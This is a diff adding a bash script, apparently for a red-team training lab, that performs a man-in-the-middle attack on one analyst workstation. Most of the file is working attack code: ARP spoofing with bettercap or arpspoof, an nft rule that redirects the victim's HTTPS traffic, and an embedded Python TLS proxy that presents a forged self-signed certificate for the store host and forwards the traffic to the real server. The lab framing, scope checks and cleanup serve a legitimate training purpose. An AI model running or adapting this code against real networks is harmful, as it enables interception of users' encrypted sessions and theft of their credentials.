@@ -1,0 +1,118 @@
+# summary: on-path attack that serves the store with a fake certificate to one analyst seat (the certificate-warning lesson)
+# runs-on: redteam
+# labs: cyb-p13
+# A red-team play: it puts sen-RT1 on the path between ONE analyst seat and the
+# store (ep-10), then presents the store over HTTPS with a certificate sen-RT1
+# made itself, so the user meets a certificate warning. It reuses the on-path
+# (ARP) setup from Campaign 5, pinned to the one seat and the store, makes a
+# self-signed certificate for store.lab.example at run time, and terminates TLS
+# on sen-RT1 forwarding to the real store. It changes no host's settings and
+# --stop restores the ARP tables and removes the redirect. Lab-only: one seat,
+# the store must be in the scope.
+#   sudo vela-play fake-cert --start --user 10.44.0.200
+#   sudo vela-play fake-cert --start --user 10.44.0.200 --store 10.44.0.70
+#   sudo vela-play fake-cert --stop
+#   vela-play fake-cert --status
+# Options:
+#   --user A    the analyst seat to target (required; must be in the scope)
+#   --store A   the store to impersonate (default the scope host on .70)
+#   --to N      the store's real HTTPS port to forward to (default 443)
+#   --name N    the certificate name to forge (default store.lab.example)
+!
+FWD_FILE="$STATE_DIR/forwarding"
+CERT="$STATE_DIR/fake.crt"; KEY="$STATE_DIR/fake.key"
+PROXY="$STATE_DIR/fake-proxy.py"
+INFO="$STATE_DIR/info"
+
+play_start() {
+  need_tool openssl
+  local user="" store="" to=443 name="store.lab.example"
+  while [[ $# -gt 0 ]]; do case "$1" in
+    --user) user="$2"; shift 2 ;; --store) store="$2"; shift 2 ;;
+    --to) to="$2"; shift 2 ;; --name) name="$2"; shift 2 ;;
+    *) die "fake-cert: unknown option $1" ;; esac; done
+  [[ -n "$user" ]] || die "give --user A (the one analyst seat to target)."
+  if [[ -z "$store" ]]; then mapfile -t h < <(scope_hosts); for a in "${h[@]}"; do [[ "$a" == *.70 ]] && store="$a"; done; fi
+  [[ -n "$store" ]] || die "no store in the scope; give --store 10.44.0.70."
+  target "$user"; target "$store"
+  [[ "$to" =~ ^[0-9]+$ ]] || die "--to takes a port number."
+  [[ "$name" =~ ^[A-Za-z0-9.-]+$ ]] || die "--name is a host name."
+
+  # 1) A self-signed certificate for the store's name (the fake the user will see).
+  openssl req -x509 -newkey rsa:2048 -nodes -days 1 -keyout "$KEY" -out "$CERT" \
+    -subj "/CN=$name" -addext "subjectAltName=DNS:$name" >/dev/null 2>&1 \
+    || die "openssl could not make the fake certificate."
+  ok "Made a self-signed certificate for $name (not signed by the lab CA)."
+
+  # 2) A TLS proxy on sen-RT1: present the fake cert, forward to the real store.
+  cat > "$PROXY" <<PY
+import socket, ssl, sys, threading
+LPORT = 8443; STORE = "$store"; TOPORT = $to; CERT = "$CERT"; KEY = "$KEY"
+ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER); ctx.load_cert_chain(CERT, KEY)
+up = ssl.create_default_context(); up.check_hostname = False; up.verify_mode = ssl.CERT_NONE
+def pipe(a, b):
+    try:
+        while True:
+            d = a.recv(65536)
+            if not d: break
+            b.sendall(d)
+    except OSError: pass
+    finally:
+        for s in (a, b):
+            try: s.close()
+            except OSError: pass
+def handle(c):
+    try:
+        raw = socket.create_connection((STORE, TOPORT), timeout=5)
+        server = up.wrap_socket(raw, server_hostname="$name")
+    except OSError:
+        c.close(); return
+    threading.Thread(target=pipe, args=(c, server), daemon=True).start()
+    threading.Thread(target=pipe, args=(server, c), daemon=True).start()
+srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+srv.bind(("0.0.0.0", LPORT)); srv.listen(16)
+while True:
+    try: raw, _ = srv.accept()
+    except OSError: break
+    try: tls = ctx.wrap_socket(raw, server_side=True)
+    except (ssl.SSLError, OSError):
+        try: raw.close()
+        except OSError: pass
+        continue
+    threading.Thread(target=handle, args=(tls,), daemon=True).start()
+PY
+  bg_start fake-proxy python3 "$PROXY"
+
+  # 3) Redirect the victim's HTTPS-to-store traffic into our proxy, and go on-path.
+  cat /proc/sys/net/ipv4/ip_forward > "$FWD_FILE"
+  sysctl -q -w net.ipv4.ip_forward=1 >/dev/null
+  nft add table ip vela_fakecert 2>/dev/null || true
+  nft add chain ip vela_fakecert prerouting '{ type nat hook prerouting priority -100 ; }' 2>/dev/null || true
+  nft add rule ip vela_fakecert prerouting ip saddr "$user" ip daddr "$store" tcp dport "$to" redirect to :8443 2>/dev/null \
+    || note "could not add the redirect rule (nft); the proxy is still up on :8443."
+  if command -v bettercap >/dev/null; then
+    bg_start fake-arp bettercap -no-colors -eval \
+      "set arp.spoof.targets $user; set arp.spoof.internal true; arp.spoof on"
+  else
+    need_tool arpspoof
+    bg_start fake-arp-a arpspoof -i "$IFACE" -t "$user" "$store"
+    bg_start fake-arp-b arpspoof -i "$IFACE" -t "$store" "$user"
+  fi
+  printf 'user=%s store=%s name=%s to=%s\n' "$user" "$store" "$name" "$to" > "$INFO"
+  ok "On the path between $user and $store; the store now answers with the fake $name certificate."
+  say "The user opens the store as normal and meets a certificate warning. --stop restores everything."
+}
+
+play_stop() {
+  bg_stop fake-arp fake-arp-a fake-arp-b fake-proxy
+  nft delete table ip vela_fakecert 2>/dev/null || true
+  if [[ -r "$FWD_FILE" ]]; then sysctl -q -w "net.ipv4.ip_forward=$(cat "$FWD_FILE")" >/dev/null; rm -f "$FWD_FILE"; fi
+  rm -f "$CERT" "$KEY" "$INFO"
+  ok "Stopped: redirect removed, forwarding restored, fake certificate shredded. ARP tables recover on their own."
+}
+
+play_status() {
+  bg_status fake-proxy fake-arp fake-arp-a fake-arp-b
+  [[ -r "$INFO" ]] && say "  $(cat "$INFO")"
+}
